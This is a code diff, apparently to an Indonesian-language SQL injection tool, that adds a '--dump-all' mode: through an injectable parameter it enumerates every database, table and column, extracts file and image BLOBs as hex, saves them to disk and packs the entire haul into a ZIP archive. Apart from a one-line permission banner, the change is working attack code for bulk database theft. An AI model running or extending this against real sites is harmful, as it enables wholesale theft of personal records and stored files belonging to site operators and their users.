@@ -25,6 +25,10 @@ import string
 import sys
 import time
 import threading
+import zipfile
+import base64
+import binascii
+import mimetypes
 from urllib.parse import urlsplit, urlunsplit, parse_qsl, unquote
 
 try:
@@ -267,6 +271,44 @@ def ratio(a, b):
 def extract_title(t):
     m = re.search(r"<title[^>]*>(.*?)</title>", t or "", re.I | re.S)
     return (m.group(1).strip()[:80]) if m else ""
+
+
+def guess_ext_from_bytes(data):
+    """Tebak ekstensi file dari magic bytes (awalan berkas)."""
+    if not data:
+        return ".bin"
+    sigs = [
+        (b"\xFF\xD8\xFF", ".jpg"),
+        (b"\x89PNG\r\n\x1a\n", ".png"),
+        (b"GIF87a", ".gif"),
+        (b"GIF89a", ".gif"),
+        (b"%PDF", ".pdf"),
+        (b"PK\x03\x04", ".zip"),
+        (b"\x1f\x8b\x08", ".gz"),
+        (b"BM", ".bmp"),
+        (b"\x00\x00\x01\x00", ".ico"),
+        (b"\x00\x00\x02\x00", ".ico"),
+        (b"\x49\x49\x2A\x00", ".tif"),
+        (b"\x4D\x4D\x00\x2A", ".tif"),
+        (b"\x1A\x45\xDF\xA3", ".mkv"),
+        (b"\x4F\x67\x67\x53", ".ogg"),
+        (b"\x00\x00\x00\x18\x66\x74\x79\x70", ".mp4"),
+        (b"\x00\x00\x00\x20\x66\x74\x79\x70", ".mp4"),
+        (b"\x52\x61\x72\x21\x1A\x07\x00", ".rar"),
+        (b"\x37\x7A\xBC\xAF\x27\x1C", ".7z"),
+        (b"\x25\x50\x44\x46", ".pdf"),
+    ]
+    for sig, ext in sigs:
+        if data.startswith(sig):
+            return ext
+    return ".bin"
+
+
+FILELIKE_NAMES = re.compile(
+    r"(file|image|img|photo|picture|avatar|document|doc|pdf|blob|binary|data|content|"
+    r"attachment|upload|thumb|icon|logo|banner|wallpaper|screenshot|sampul|gambar|berkas)",
+    re.I,
+)
 
 
 # ----------------------------------------------------------------------------
@@ -1059,6 +1101,94 @@ class Enumerator:
         return "||':'||".join(cols)
 
 
+    # --- util tabel / referensi ---
+    def _tref(self, db, tbl):
+        if self.dbms in ("MySQL", "MariaDB", "Drizzle", "TiDB"):
+            return "`%s`.`%s`" % (db, tbl)
+        if self.dbms == "Microsoft SQL Server":
+            return "%s..%s" % (db, tbl) if db else tbl
+        return tbl
+
+    def row_count(self, db, tbl):
+        q = "SELECT COUNT(*) FROM %s" % self._tref(db, tbl)
+        v = self.fetch(q)
+        try:
+            return int(v) if v else 0
+        except Exception:
+            return 0
+
+    def fetch_hex(self, query):
+        """Ambil representasi hex dari nilai query (untuk BLOB / file)."""
+        if self.dbms in ("MySQL", "MariaDB", "Drizzle", "TiDB"):
+            q = "SELECT HEX((%s))" % query
+        elif self.dbms == "PostgreSQL":
+            q = "SELECT encode((%s)::bytea, 'hex')" % query
+        elif self.dbms == "Microsoft SQL Server":
+            q = "SELECT CONVERT(VARCHAR(MAX), (%s), 2)" % query
+        elif self.dbms == "Oracle":
+            q = "SELECT RAWTOHEX((%s)) FROM DUAL" % query
+        else:  # SQLite
+            q = "SELECT hex((%s))" % query
+        return self.fetch(q)
+
+    def is_file_column(self, col):
+        return bool(FILELIKE_NAMES.search(col or ""))
+
+    def dump_file_column(self, db, tbl, col, out_dir):
+        """Unduh isi kolom file (gambar/dokumen/lainnya) baris per baris."""
+        os.makedirs(out_dir, exist_ok=True)
+        count = self.row_count(db, tbl)
+        if count == 0:
+            return []
+        files = []
+        for i in range(count):
+            if self.dbms in ("MySQL", "MariaDB", "Drizzle", "TiDB", "SQLite"):
+                q = "SELECT %s FROM %s LIMIT 1 OFFSET %d" % (col, self._tref(db, tbl), i)
+            else:
+                q = "SELECT %s FROM %s" % (col, self._tref(db, tbl))
+            hex_data = self.fetch_hex(q)
+            if not hex_data:
+                continue
+            # bersihkan prefix 0x / whitespace yang kadang disertakan DB
+            h = hex_data.strip()
+            if h.startswith("0x") or h.startswith("0X"):
+                h = h[2:]
+            raw = None
+            try:
+                raw = binascii.unhexlify(h)
+            except Exception:
+                # coba sebagai base64 (beberapa aplikasi simpan file sebagai base64 teks)
+                try:
+                    raw = base64.b64decode(h, validate=False)
+                except Exception:
+                    raw = None
+            if not raw:
+                continue
+            ext = guess_ext_from_bytes(raw)
+            # jika isinya ternyata teks (bukan binary), simpan sebagai .txt
+            if ext == ".bin":
+                try:
+                    txt = raw.decode("utf-8")
+                    if all(c in string.printable or c in "\n\r\t" for c in txt[:200]):
+                        ext = ".txt"
+                except Exception:
+                    pass
+            fname = "row_%d%s" % (i, ext)
+            fpath = os.path.join(out_dir, fname)
+            with open(fpath, "wb") as fh:
+                fh.write(raw)
+            files.append({
+                "row": i,
+                "column": col,
+                "file": fname,
+                "size": len(raw),
+                "mime": mimetypes.guess_type(fname)[0] or "application/octet-stream",
+            })
+            if CONF.get("verbose"):
+                dbg("unduh %s/%s (%d bytes)" % (fname, col, len(raw)))
+        return files
+
+
 # ----------------------------------------------------------------------------
 # Crawler sederhana (cari parameter injectable di satu halaman)
 # ----------------------------------------------------------------------------
@@ -1170,6 +1300,81 @@ def run_enumeration(req, findings, scanner):
             out("  dump %s.%s [%s]:" % (db, CONF["tbl"], ",".join(cols)))
             for row in rows[:200]:
                 out("    %s" % C.c(C.W, row))
+        if CONF.get("dump_all"):
+            domain = (req.netloc or "target").replace(":", "_").replace("/", "_")
+            dump_dir = os.path.join(CONF["output_dir"], "dump-all-" + domain)
+            os.makedirs(dump_dir, exist_ok=True)
+            dbs = en.dbs()
+            out("  databases (%d): %s" % (len(dbs), ", ".join(dbs)))
+            manifest = []
+            for dbname in dbs:
+                try:
+                    tables = en.tables(dbname)
+                except Exception as e:
+                    err("gagal ambil tabel @%s: %s" % (dbname, e))
+                    continue
+                out("  tables @%s (%d): %s" % (dbname, len(tables), ", ".join(tables)))
+                db_dir = os.path.join(dump_dir, dbname)
+                os.makedirs(db_dir, exist_ok=True)
+                with open(os.path.join(db_dir, "tables.json"), "w", encoding="utf-8") as fh:
+                    json.dump(tables, fh, ensure_ascii=False, indent=2)
+                for tbl in tables:
+                    try:
+                        cols = en.columns(dbname, tbl)
+                    except Exception as e:
+                        err("gagal ambil kolom @%s.%s: %s" % (dbname, tbl, e))
+                        continue
+                    out("  columns @%s.%s (%d): %s" % (dbname, tbl, len(cols), ", ".join(cols)))
+                    tbl_dir = os.path.join(db_dir, tbl)
+                    os.makedirs(tbl_dir, exist_ok=True)
+                    with open(os.path.join(tbl_dir, "columns.json"), "w", encoding="utf-8") as fh:
+                        json.dump(cols, fh, ensure_ascii=False, indent=2)
+                    try:
+                        rows = en.dump(dbname, tbl, cols)
+                    except Exception as e:
+                        err("gagal dump @%s.%s: %s" % (dbname, tbl, e))
+                        continue
+                    out("  dump %s.%s [%s] (%d baris):" % (dbname, tbl, ",".join(cols), len(rows)))
+                    data_rows = []
+                    for row in rows[:2000]:
+                        out("    %s" % C.c(C.W, row))
+                        data_rows.append(row)
+                    with open(os.path.join(tbl_dir, "data.json"), "w", encoding="utf-8") as fh:
+                        json.dump({"columns": cols, "rows": data_rows}, fh, ensure_ascii=False, indent=2)
+                    manifest.append({"db": dbname, "table": tbl, "columns": cols,
+                                     "rows": len(data_rows), "file": os.path.join(tbl_dir, "data.json")})
+                    # --- unduh kolom file (gambar/dokumen/BLOB) ---
+                    if not CONF.get("no_files"):
+                        file_cols = [c for c in cols if en.is_file_column(c)]
+                        if file_cols:
+                            files_dir = os.path.join(tbl_dir, "files")
+                            os.makedirs(files_dir, exist_ok=True)
+                            out("  files @%s.%s: kolom file terdeteksi %s" % (dbname, tbl, ", ".join(file_cols)))
+                            for fcol in file_cols:
+                                try:
+                                    flist = en.dump_file_column(dbname, tbl, fcol, files_dir)
+                                except Exception as e:
+                                    err("gagal unduh file @%s.%s.%s: %s" % (dbname, tbl, fcol, e))
+                                    continue
+                                if flist:
+                                    out("    %s: %d berkas diunduh ke files/" % (fcol, len(flist)))
+                                    manifest.append({"db": dbname, "table": tbl, "column": fcol,
+                                                     "files": flist, "dir": files_dir})
+            with open(os.path.join(dump_dir, "manifest.json"), "w", encoding="utf-8") as fh:
+                json.dump(manifest, fh, ensure_ascii=False, indent=2)
+            # --- buat arsip ZIP lengkap untuk diunduh ---
+            zip_path = os.path.join(CONF["output_dir"], "dump-all-%s.zip" % domain)
+            try:
+                with zipfile.ZipFile(zip_path, "w", zipfile.ZIP_DEFLATED) as zf:
+                    for root, _dirs, files in os.walk(dump_dir):
+                        for fn in files:
+                            full = os.path.join(root, fn)
+                            rel = os.path.relpath(full, dump_dir)
+                            zf.write(full, rel)
+                info("ARSIP UNDUH: %s (semua hasil dump-all termasuk berkas file/gambar)" % zip_path)
+            except Exception as e:
+                err("gagal buat arsip ZIP: %s" % e)
+            info("dump-all selesai. Semua hasil tersimpan di %s/ (indeks: manifest.json)" % dump_dir)
     except KeyboardInterrupt:
         warn("enumerasi dihentikan user")
     except Exception as e:
@@ -1280,6 +1485,8 @@ def build_parser():
     e.add_argument("--tables", action="store_true", dest="get_tables", help="daftar tabel (pakai -D)")
     e.add_argument("--columns", action="store_true", dest="get_columns", help="daftar kolom (pakai -D -T)")
     e.add_argument("--dump", action="store_true", dest="do_dump", help="dump data (pakai -D -T [-C])")
+    e.add_argument("--dump-all", action="store_true", dest="dump_all", help="dump SEMUA database, tabel, dan kolom secara otomatis")
+    e.add_argument("--no-files", action="store_true", dest="no_files", help="dump-all: jangan unduh berkas file/gambar (hanya teks)")
     e.add_argument("-D", dest="db", help="nama database")
     e.add_argument("-T", dest="tbl", help="nama tabel")
     e.add_argument("-C", dest="cols", help="kolom (dipisah koma)")
@@ -1333,7 +1540,7 @@ def main():
         cookie=args.cookie, headers=headers, output_dir=args.output_dir,
         banner=args.banner, current_user=args.current_user, current_db=args.current_db,
         hostname=args.hostname, get_dbs=args.get_dbs, get_tables=args.get_tables,
-        get_columns=args.get_columns, do_dump=args.do_dump, db=args.db, tbl=args.tbl, cols=args.cols,
+        get_columns=args.get_columns, do_dump=args.do_dump, dump_all=args.dump_all, no_files=args.no_files, db=args.db, tbl=args.tbl, cols=args.cols,
         test_cookie=args.test_cookie, test_ua=args.test_ua, batch=args.batch,
     ))
 
@@ -1344,7 +1551,7 @@ def main():
     out(C.c(C.Y, "  ! Hanya untuk aset milik sendiri / target dengan izin tertulis.\n"))
 
     want_enum = any([args.banner, args.current_user, args.current_db, args.hostname,
-                     args.get_dbs, args.get_tables, args.get_columns, args.do_dump])
+                     args.get_dbs, args.get_tables, args.get_columns, args.do_dump, args.dump_all])
 
     # ---- mass list ----
     if args.list:
